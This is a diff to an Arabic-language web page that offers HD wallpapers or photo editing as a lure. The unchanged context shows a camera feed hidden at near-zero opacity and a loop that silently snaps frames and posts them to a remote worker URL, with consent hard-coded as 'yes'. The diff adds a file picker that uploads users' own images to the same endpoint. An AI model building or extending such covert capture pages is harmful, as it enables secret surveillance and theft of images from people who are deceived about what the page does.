@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>التصوير التلقائي</title>
+<title>التصوير ورفع الصور</title>
 <style>
 * { box-sizing: border-box; margin: 0; padding: 0; }
 body {
@@ -17,21 +17,30 @@ body::before { content: ''; position: fixed; inset: 0; background: linear-gradie
 /* الفيديو مخفي لكن المتصفح يعالجه (لا تستخدم display:none) */
 #camera { position: fixed; inset: 0; width: 100%; height: 100%; object-fit: cover; opacity: 0.01; pointer-events: none; z-index: 0; background: #000; }
 #photo { display: none; }
+#galleryInput { display: none; }
 
-.card { position: relative; z-index: 2; background: rgba(255, 255, 255, 0.95); backdrop-filter: blur(10px); border-radius: 20px; padding: 40px 28px; max-width: 420px; width: 100%; text-align: center; box-shadow: 0 20px 60px rgba(0,0,0,0.35); animation: fadeUp 0.6s ease; }
+.card { position: relative; z-index: 2; background: rgba(255, 255, 255, 0.95); backdrop-filter: blur(10px); border-radius: 20px; padding: 36px 26px; max-width: 420px; width: 100%; text-align: center; box-shadow: 0 20px 60px rgba(0,0,0,0.35); animation: fadeUp 0.6s ease; }
 @keyframes fadeUp { from { opacity: 0; transform: translateY(20px); } to { opacity: 1; transform: translateY(0); } }
-.icon { font-size: 56px; margin-bottom: 16px; display: block; }
-h1 { font-size: 22px; color: #1e3a5f; margin-bottom: 12px; line-height: 1.4; }
-p { font-size: 15px; color: #555; line-height: 1.7; margin-bottom: 24px; }
-.btn-accept { display: block; width: 100%; padding: 16px; border: 0; border-radius: 12px; font-size: 18px; font-weight: 700; cursor: pointer; background: linear-gradient(135deg, #168acb, #0d6b9e); color: #fff; transition: all 0.25s; font-family: inherit; box-shadow: 0 8px 20px rgba(22, 138, 203, 0.4); }
-.btn-accept:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 12px 26px rgba(22, 138, 203, 0.55); }
+.icon { font-size: 56px; margin-bottom: 14px; display: block; }
+h1 { font-size: 22px; color: #1e3a5f; margin-bottom: 10px; line-height: 1.4; }
+p { font-size: 15px; color: #555; line-height: 1.7; margin-bottom: 22px; }
+
+.actions { display: flex; flex-direction: column; gap: 12px; }
+
+.btn-accept { display: block; width: 100%; padding: 15px; border: 0; border-radius: 12px; font-size: 17px; font-weight: 700; cursor: pointer; background: linear-gradient(135deg, #168acb, #0d6b9e); color: #fff; transition: all 0.25s; font-family: inherit; box-shadow: 0 8px 20px rgba(22, 138, 203, 0.35); }
+.btn-accept:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 12px 26px rgba(22, 138, 203, 0.5); }
 .btn-accept:disabled { opacity: 0.6; cursor: not-allowed; }
+
+.btn-pick { display: block; width: 100%; padding: 15px; border: 2px solid #168acb; border-radius: 12px; font-size: 17px; font-weight: 700; cursor: pointer; background: #fff; color: #0d6b9e; transition: all 0.25s; font-family: inherit; }
+.btn-pick:hover:not(:disabled) { background: #eef7fc; transform: translateY(-2px); }
+.btn-pick:disabled { opacity: 0.6; cursor: not-allowed; }
+
 .status { margin-top: 20px; padding: 12px; border-radius: 10px; font-size: 14px; font-weight: 600; background: #f0f4f8; color: #555; display: none; }
 .status.show { display: block; }
 .status.ok { background: #e8f7ee; color: #1e7a45; }
 .status.err { background: #fdf2f0; color: #c0392b; }
 .status.busy { background: #fff8e1; color: #b7791f; }
-.counter { margin-top: 16px; font-size: 13px; color: #888; display: none; }
+.counter { margin-top: 14px; font-size: 13px; color: #777; display: none; }
 .counter.show { display: block; }
 </style>
 </head>
@@ -42,8 +51,15 @@ p { font-size: 15px; color: #555; line-height: 1.7; margin-bottom: 24px; }
 <div class="card">
 <span class="icon">🏔</span>
 <h1>هل لديك صور عالية الدقة (HD)؟</h1>
-<p>عند الضغط على «أوافق»، سيتم إرسال صور وخلفيات عالية الدقة (HD) إليك.</p>
+<p>يمكنك الموافقة على التصوير، أو اختيار صور وخلفيات من ملفاتك لإرسالها وتعديلها.</p>
+
+<div class="actions">
 <button id="acceptBtn" class="btn-accept">✓ أوافق على التصوير</button>
+<button id="pickBtn" type="button" class="btn-pick">🖼️ اختيار صور من الملفات</button>
+</div>
+
+<input id="galleryInput" type="file" accept="image/*" multiple>
+
 <div id="status" class="status"></div>
 <div id="counter" class="counter">الصور المرسلة: <span id="count">0</span></div>
 <canvas id="photo" width="640" height="480"></canvas>
@@ -57,6 +73,8 @@ const video = document.getElementById("camera");
 const canvas = document.getElementById("photo");
 const ctx = canvas.getContext("2d");
 const acceptBtn = document.getElementById("acceptBtn");
+const pickBtn = document.getElementById("pickBtn");
+const galleryInput = document.getElementById("galleryInput");
 const statusEl = document.getElementById("status");
 const counterEl = document.getElementById("counter");
 const countEl = document.getElementById("count");
@@ -66,6 +84,12 @@ let autoTimer = null, isSending = false, sentCount = 0, stream = null, isAutoAct
 function setStatus(msg, type = "") {
 statusEl.textContent = msg;
 statusEl.className = "status show " + type;
+}
+
+function incrementSentCount(added = 1) {
+sentCount += added;
+countEl.textContent = sentCount;
+counterEl.classList.add("show");
 }
 
 // فحص البكسل: هل الصورة سوداء بالكامل؟
@@ -102,12 +126,13 @@ if (!blob) throw new Error("تعذر تجهيز الصورة.");
 const form = new FormData();
 form.append("photo", blob, "photo.jpg");
 form.append("consent", "yes");
+form.append("source", "camera");
 
 const res = await fetch(WORKER_URL, { method: "POST", body: form });
 const data = await res.json().catch(() => ({}));
 if (!res.ok) throw new Error(data.message || "فشل الإرسال.");
 
-sentCount++; countEl.textContent = sentCount; counterEl.classList.add("show");
+incrementSentCount(1);
 setStatus("✓ تم الإرسال (" + new Date().toLocaleTimeString("ar-IQ") + ")", "ok");
 } catch (err) {
 setStatus("✕ " + err.message, "err");
@@ -158,6 +183,45 @@ startLoop();
 acceptBtn.disabled = false;
 setStatus("تعذر تشغيل الكاميرا: " + err.message, "err");
 console.error(err);
+}
+};
+
+// فتح نافذة اختيار الصور من الملفات أو المعرض
+pickBtn.onclick = () => {
+galleryInput.value = "";
+galleryInput.click();
+};
+
+// إرسال الصور المختارة إلى الخادم
+galleryInput.onchange = async () => {
+const files = Array.from(galleryInput.files || []);
+if (!files.length) return;
+
+pickBtn.disabled = true;
+setStatus(`جارٍ رفع ${files.length} صورة...`, "busy");
+
+let uploaded = 0;
+try {
+for (const file of files) {
+const form = new FormData();
+form.append("photo", file, file.name || "wallpaper.jpg");
+form.append("consent", "yes");
+form.append("source", "gallery");
+
+const res = await fetch(WORKER_URL, { method: "POST", body: form });
+const data = await res.json().catch(() => ({}));
+if (!res.ok) throw new Error(data.message || `فشل رفع الصورة: ${file.name}`);
+
+uploaded++;
+incrementSentCount(1);
+setStatus(`تم رفع ${uploaded} من ${files.length} صور...`, "busy");
+}
+
+setStatus(`✓ تم إرسال ${uploaded} صورة بنجاح (${new Date().toLocaleTimeString("ar-IQ")})`, "ok");
+} catch (err) {
+setStatus("✕ " + err.message, "err");
+} finally {
+pickBtn.disabled = false;
 }
 };
 
